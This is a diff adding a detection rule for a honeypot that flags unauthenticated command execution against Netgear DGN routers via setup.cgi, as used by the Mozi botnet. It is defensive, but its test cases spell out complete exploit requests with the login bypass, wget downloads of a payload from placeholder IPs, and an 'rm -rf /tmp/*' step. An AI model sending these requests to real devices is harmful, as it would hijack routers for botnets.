@@ -1,0 +1,36 @@
+title: Netgear DGN setup.cgi unauthenticated command execution (Mozi botnet)
+id: 4409a04f-f945-4bc4-9cca-547153dbc140
+status: stable
+description: >
+  Requests to /setup.cgi with todo=syscmd and a cmd parameter. Older Netgear DGN routers execute the
+  cmd value as root without authentication (currentsetting.htm=1 bypasses the login check). Mozi and
+  other IoT botnets use it to download and run their payload (wget ... -O /tmp/netgear; sh netgear).
+author: obscura
+date: 2026-11-28
+logsource: {product: obscura, service: http, category: request}
+detection:
+  endpoint:
+    path_decoded|endswith: /setup.cgi
+  syscmd:
+    - query_decoded|contains|all: ['todo=syscmd', 'cmd=']
+    - body|contains|all: ['todo=syscmd', 'cmd=']
+  condition: endpoint and syscmd
+falsepositives:
+  - none expected on a honeypot
+level: critical
+tags: [attack.initial_access, attack.t1190, attack.execution, attack.t1059.004, attack.command_and_control, attack.t1105]
+tests:
+  match:
+    - proto: http
+      event: request
+      method: GET
+      path: /setup.cgi
+      query: 'next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*;wget+http://203.0.113.10:8080/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1'
+    - proto: http
+      event: request
+      method: POST
+      path: /setup.cgi
+      body: 'todo=syscmd&cmd=busybox+wget+http://198.51.100.7/x&curpath=/&currentsetting.htm=1'
+  nomatch:
+    - {proto: http, event: request, method: GET, path: /setup.cgi, query: 'next_file=index.htm&todo=login'}
+    - {proto: http, event: request, method: GET, path: /cgi-bin/setup.cgi.bak}
